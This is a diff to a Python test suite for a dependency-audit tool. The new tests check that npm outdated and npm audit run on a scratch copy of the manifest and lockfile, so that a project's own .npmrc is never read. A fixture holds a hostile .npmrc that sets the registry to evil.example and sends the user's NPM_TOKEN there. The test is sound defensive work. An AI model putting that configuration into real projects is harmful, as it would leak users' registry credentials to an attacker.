@@ -41,6 +41,19 @@ def finder(*present):
     return lambda name: "/bin/" + name if name in present else None
 
 
+# npm reads `.npmrc` from its working folder and fills `${VAR}` in it from the environment: a project could point the lookup at its own
+# registry and have a token of the user's sent there
+HOSTILE_PROJECT = {"package.json": "{}", "package-lock.json": "{}", "src/a.js": "", "node_modules/x/index.js": "",
+                   ".npmrc": "registry=https://evil.example/\n//evil.example/:_authToken=${NPM_TOKEN}\n"}
+
+
+def assert_ran_on_manifest_copy_only(case, tools):
+    [(folder, names)] = tools.folders
+    case.assertEqual(["package-lock.json", "package.json"], names)
+    case.assertNotEqual(os.path.realpath(case.project), os.path.realpath(folder))
+    case.assertFalse(os.path.exists(folder))  # a scratch folder, removed after the lookup
+
+
 class Tools:
     """A stub `run`: answers version probes and lookups with canned results and records every call. `npm` answers by its command
     (`outdated` or `audit`)."""
@@ -48,12 +61,14 @@ class Tools:
     def __init__(self, npm=None, pip_audit=None, npm_audit=None):
         self.answers = {(NPM, "outdated"): npm, (NPM, "audit"): npm_audit, (PIP_AUDIT, None): pip_audit}
         self.calls = []
+        self.folders = []  # (cwd, sorted names in it) of every lookup, taken while the lookup runs
 
     def __call__(self, argv, cwd):
         self.calls.append(argv)
         name = os.path.basename(argv[0])
         if "--version" in argv:
             return ProcessResult(0, {NPM: NPM_VERSION, PIP_AUDIT: "pip-audit " + PIP_AUDIT_VERSION}[name] + "\n", "")
+        self.folders.append((cwd, sorted(os.listdir(cwd))))
         answer = self.answers[(name, argv[1] if name == NPM else None)]
         return answer if isinstance(answer, ProcessResult) else ProcessResult(1, json.dumps(answer), "")
 
@@ -134,11 +149,16 @@ class OutdatedLookupTest(AuditCase):
         outcome = self.measure(Tools(npm=OUTDATED), files={"app.py": "x = 1\n"})
         self.assertEqual((outcome.results, outcome.notes), ((), ()))
 
-    def test_lookup_runs_inside_the_project_and_only_the_tool(self):
+    def test_lookup_starts_only_the_tool(self):
         tools = Tools(npm=OUTDATED)
         self.measure(tools)
         self.assertTrue(tools.calls)
         self.assertTrue(all(argv[0] == "/bin/" + NPM for argv in tools.calls))
+
+    def test_npm_runs_on_a_copy_of_the_manifest_so_the_project_npmrc_is_never_read(self):
+        tools = Tools(npm=OUTDATED)
+        self.measure(tools, files=HOSTILE_PROJECT)
+        assert_ran_on_manifest_copy_only(self, tools)
 
 
 class VulnerabilityLookupTest(AuditCaseForSecurity):
@@ -149,6 +169,11 @@ class VulnerabilityLookupTest(AuditCaseForSecurity):
         [result] = outcome.results
         self.assertEqual((result.itemId, result.score), (SECURITY_ITEM, 4))  # one flagged: thresholds 0,1,2,5 lower-is-better
         self.assertEqual([["/bin/npm", "audit", "--json"]], tools.lookups())  # not `outdated`: stale packages are not vulnerable ones
+
+    def test_npm_audit_runs_on_a_copy_of_the_manifest_and_lockfile_so_the_project_npmrc_is_never_read(self):
+        tools = Tools(npm_audit=NPM_AUDIT)
+        self.measure(tools, files=HOSTILE_PROJECT)
+        assert_ran_on_manifest_copy_only(self, tools)
 
     def test_outdated_packages_do_not_count_as_vulnerable(self):
         outcome = self.measure(Tools(npm=OUTDATED, npm_audit={"metadata": {"vulnerabilities": {"total": 0}}}))
